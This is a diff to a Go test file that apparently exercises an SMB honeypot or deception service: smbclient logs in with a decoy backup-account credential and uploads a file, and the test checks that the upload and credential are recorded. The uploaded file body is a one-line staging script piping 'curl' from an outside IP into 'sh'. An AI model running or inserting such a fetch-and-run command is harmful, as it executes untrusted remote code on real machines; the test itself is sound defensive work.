@@ -6,6 +6,7 @@ import (
 	"net"
 	"os"
 	"os/exec"
+	"path/filepath"
 	"sync"
 	"testing"
 	"time"
@@ -257,4 +258,41 @@ c.logoff()
 		t.Fatalf("credential %+v", ev.Detail.Credential)
 	}
 	t.Logf("impacket: %s", out)
+}
+
+// Samba's own client writes a file the way a script on a Linux box does
+// (VER-008). Skipped where smbclient is not installed.
+func TestSambaSmbclientPutsAFile(t *testing.T) {
+	if _, err := exec.LookPath("smbclient"); err != nil {
+		t.Skip("smbclient is not installed")
+	}
+	addr, rec, up := uploadEngine(t, "research", true)
+	host, port, _ := net.SplitHostPort(addr)
+	local := filepath.Join(t.TempDir(), "stage.sh")
+	body := []byte("#!/bin/sh\ncurl -s http://203.0.113.7/x | sh\n")
+	if err := os.WriteFile(local, body, 0o600); err != nil {
+		t.Fatal(err)
+	}
+	cmd := exec.Command("smbclient", "//"+host+"/backups", "-p", port, "-U", `CORP\svc-backup%Winter2026!`,
+		"-m", "SMB2", "-t", "10", "-c", `mkdir tools; put `+local+` tools\stage.sh`)
+	cmd.Env = append(os.Environ(), "HOME="+t.TempDir())
+	out, err := cmd.CombinedOutput()
+	if err != nil {
+		t.Fatalf("smbclient: %v\n%s", err, out)
+	}
+	ev := rec.next(t)
+	select {
+	case <-up.got:
+	case <-time.After(5 * time.Second):
+		t.Fatalf("no upload; smbclient said:\n%s", out)
+	}
+	up.mu.Lock()
+	defer up.mu.Unlock()
+	if len(up.files) != 1 || up.files[0].Name != `tools\stage.sh` || !bytes.Equal(up.files[0].Data, body) {
+		t.Fatalf("files %+v\n%s", up.files, out)
+	}
+	if ev.Detail.Credential == nil || ev.Detail.Credential.Username != "svc-backup" {
+		t.Fatalf("credential %+v", ev.Detail.Credential)
+	}
+	t.Logf("smbclient: %s", out)
 }
